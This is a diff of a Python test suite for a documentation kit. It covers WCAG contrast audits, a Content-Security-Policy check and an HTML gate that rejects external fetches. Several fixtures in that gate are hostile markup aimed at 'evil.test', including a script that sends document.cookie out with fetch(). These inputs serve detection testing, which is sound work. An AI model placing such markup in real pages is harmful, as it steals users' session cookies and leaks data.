@@ -97,15 +97,33 @@ class TestDesignSystem(unittest.TestCase):
         errors = doc_kit.css.audit_wcag_css(css)
         self.assertEqual(errors, [], f"WCAG AA contrast errors: {errors}")
 
-        # Verify low-contrast failure is caught with the exact failing token on BOTH dark and light themes
-        bad_dark = ":root{--bg-canvas:#111214;--ink-primary:#555555;}"
-        bad_light = ':root[data-theme="light"]{--bg-canvas:#f7f8fa;--ink-muted:#aaaaaa;}'
-        dark_errs = doc_kit.css.audit_wcag_css(bad_dark)
-        light_errs = doc_kit.css.audit_wcag_css(bad_light)
-        self.assertEqual(len(dark_errs), 1)
-        self.assertIn("WCAG AA contrast failure [dark]: --ink-primary", dark_errs[0])
-        self.assertEqual(len(light_errs), 1)
-        self.assertIn("WCAG AA contrast failure [light]: --ink-muted", light_errs[0])
+        # Verify low-contrast failure is caught with the exact failing token on dark, light and print (#73)
+        built = BUILT_CSS.read_text(encoding="utf-8")
+        light_at = built.index(":root[data-theme")
+        print_at = built.index("@media print")
+        cases = [
+            ("dark", built.replace("--ink-primary:#f4f6f9", "--ink-primary:#555555", 1), "[dark]: --ink-primary"),
+            ("light", built[:light_at] + built[light_at:].replace("--ink-muted:", "--ink-muted:#aaaaaa;--x:", 1), "[light]: --ink-muted"),
+            (
+                "status",
+                built[:light_at] + built[light_at:].replace("--status-warn:#9a5b00", "--status-warn:#c08a30", 1),
+                "[light]: --status-warn",
+            ),
+            ("hover", built.replace("--accent-hover:#96caff", "--accent-hover:#3a4a60", 1), "[dark]: --accent-hover"),
+            ("print", built[:print_at] + built[print_at:].replace("--ink-muted:", "--ink-muted:#bbbbbb;--x:", 1), "[print]: --ink-muted"),
+        ]
+        for label, bad_css, needle in cases:
+            errs = doc_kit.css.audit_wcag_css(bad_css)
+            self.assertTrue(errs, label)
+            for err in errs:
+                self.assertIn(f"WCAG AA contrast failure {needle}", err)
+
+        # Nothing to audit is a failure, not a pass
+        self.assertIn("WCAG audit: no :root dark theme tokens found", doc_kit.css.audit_wcag_css(""))
+        no_light = re.sub(r":root\[data-theme=[^{]*\{[^}]*\}", "", built)
+        self.assertIn("WCAG audit: no :root[data-theme=light] theme tokens found", doc_kit.css.audit_wcag_css(no_light))
+        rgb = built.replace("--ink-body:#dde1e8", "--ink-body:rgb(221,225,232)", 1)
+        self.assertEqual(doc_kit.css.audit_wcag_css(rgb), ["WCAG audit [dark]: --ink-body is missing or not a #rgb / #rrggbb color"])
 
     def test_spacing_tokens_are_multiples_of_4px_in_rem(self):
         css = SRC_CSS.read_text(encoding="utf-8")
@@ -487,6 +505,30 @@ Second card.
                 "<a href=javascript:>",
             ),
             ("form_action", wrap_body('<form action="javascript:x"></form>'), kit, "script-capable markup forbidden", "<form action="),
+            ("svg_image", wrap_body('<svg><image href="https://evil.test/x.png"/></svg>'), kit, "external fetch forbidden", "<image href>"),
+            (
+                "svg_use",
+                wrap_body('<svg><use xlink:href="https://evil.test/s.svg#a"/></svg>'),
+                kit,
+                "external fetch forbidden",
+                "<use xlink:href>",
+            ),
+            ("ping", wrap_body('<a href="#x" id="x" ping="https://evil.test/p">x</a>'), kit, "external fetch forbidden", "<a ping>"),
+            ("form_post", wrap_body('<form action="https://evil.test/f"></form>'), kit, "external fetch forbidden", "<form action>"),
+            (
+                "fig_style_url",
+                wrap_body('<figure class="dk-fig"><div style="background:url(https://evil.test/b.png)"></div></figure>'),
+                kit,
+                "external fetch forbidden",
+                "<div style=url()>",
+            ),
+            (
+                "script_fetch",
+                wrap_body("<script>fetch('https://evil.test/'+document.cookie)</script>"),
+                kit,
+                "network call in <script>",
+                "",
+            ),
         ]
         for label, html_doc, exp_kit, must_have, detail in gate_cases:
             probs = doc_kit.check.check_page_html(html_doc, expected_kit=exp_kit)
@@ -701,7 +743,7 @@ Second card.
         self.assertEqual(doc_kit.check.check_page_html(page, expected_kit=kit), [])
         self.assertIn('aria-label="設定するへのリンク"', ja)
         dup = doc_kit.page.assemble_document(title="T", lang="en", body_html='<p id="x">a</p><p id="x">b</p>', kit_css=kit)
-        self.assertEqual(doc_kit.check.check_page_html(dup, expected_kit=kit), ["duplicate id: x (line 16)"])
+        self.assertEqual(doc_kit.check.check_page_html(dup, expected_kit=kit), ["duplicate id: x (line 17)"])
 
     def test_cli_errors_are_one_line_messages_not_tracebacks(self):
         """#76: a missing or non-UTF-8 input, a bad option value or a missing browser ends with one line, not a traceback."""
@@ -746,6 +788,23 @@ Second card.
         """#76: the minifier tokenizes strings before it drops comments."""
         css = "a{content:\"/* not a comment */\"}/* real */b{d:'x /* y */'} /* c */ e{f:g}"
         self.assertEqual(doc_kit.css.minify_css(css), "a{content:\"/* not a comment */\"}b{d:'x /* y */'}e{f:g}")
+
+    def test_built_pages_carry_an_offline_content_security_policy(self):
+        """#73: the browser itself keeps a built page offline; dev pages may still reach their own event stream."""
+        kit = BUILT_CSS.read_text(encoding="utf-8").strip()
+        page = doc_kit.page.assemble_document(title="T", lang="en", body_html="<p>x</p>", kit_css=kit)
+        csp = re.search(r'<meta http-equiv="Content-Security-Policy" content="([^"]+)">', page)
+        self.assertIsNotNone(csp)
+        self.assertLess(page.index("Content-Security-Policy"), page.index("<style"), "the policy comes before anything it governs")
+        directives = dict(d.strip().split(" ", 1) for d in csp.group(1).split(";") if d.strip())
+        self.assertEqual(directives["default-src"], "'none'")
+        self.assertEqual(directives["img-src"], "data:")
+        self.assertEqual(directives["base-uri"], "'none'")
+        self.assertEqual(directives["form-action"], "'none'")
+        self.assertNotIn("connect-src", directives)
+        dev = doc_kit.page.assemble_document(title="T", lang="en", body_html="<p>x</p>", kit_css=kit, dev_reload=True)
+        self.assertIn("connect-src 'self'", dev)
+        self.assertEqual(doc_kit.check.check_page_html(page, expected_kit=kit), [])
 
     _RUNBOOK_MD = """---
 badge: v1.0
@@ -1041,8 +1100,7 @@ dockit build release.md
             p = pathlib.Path(td)
             good_css = p / "good.css"
             good_css.write_text(
-                ":root { --bg-canvas: #111214; --ink-primary: #f5f5f5; }\n/* comment */\nbody { color: var(--ink-primary); }\n",
-                encoding="utf-8",
+                SRC_CSS.read_text(encoding="utf-8") + "\n/* comment */\nbody { color: var(--ink-primary); }\n", encoding="utf-8"
             )
             out_ok = p / "good.min.css"
             r_ok = run_cli("minify", str(good_css), "-o", str(out_ok))
@@ -1050,7 +1108,15 @@ dockit build release.md
             self.assertEqual(out_ok.read_text(encoding="utf-8"), doc_kit.css.minify_css(good_css.read_text(encoding="utf-8")) + "\n")
 
             bad_css = p / "bad.css"
-            bad_css.write_text(":root { --bg-canvas: #111214; --ink-primary: #444444; }\n", encoding="utf-8")
+            bad_css.write_text(
+                re.sub(r"--ink-primary: #[0-9a-f]{6}", "--ink-primary: #444444", SRC_CSS.read_text(encoding="utf-8"), count=1),
+                encoding="utf-8",
+            )
+            partial_css = p / "partial.css"
+            partial_css.write_text(":root { --bg-canvas: #111214; --ink-primary: #f5f5f5; }\n", encoding="utf-8")
+            r_partial = run_cli("minify", str(partial_css), "-o", str(p / "partial.min.css"))
+            self.assertEqual(r_partial.returncode, 1, "a stylesheet without the theme tokens is not a pass (#73)")
+            self.assertIn("WCAG audit [dark]: --bg-surface is missing", r_partial.stderr)
             out_bad = p / "bad.min.css"
             r_bad = run_cli("minify", str(bad_css), "-o", str(out_bad))
             self.assertEqual(r_bad.returncode, 1)
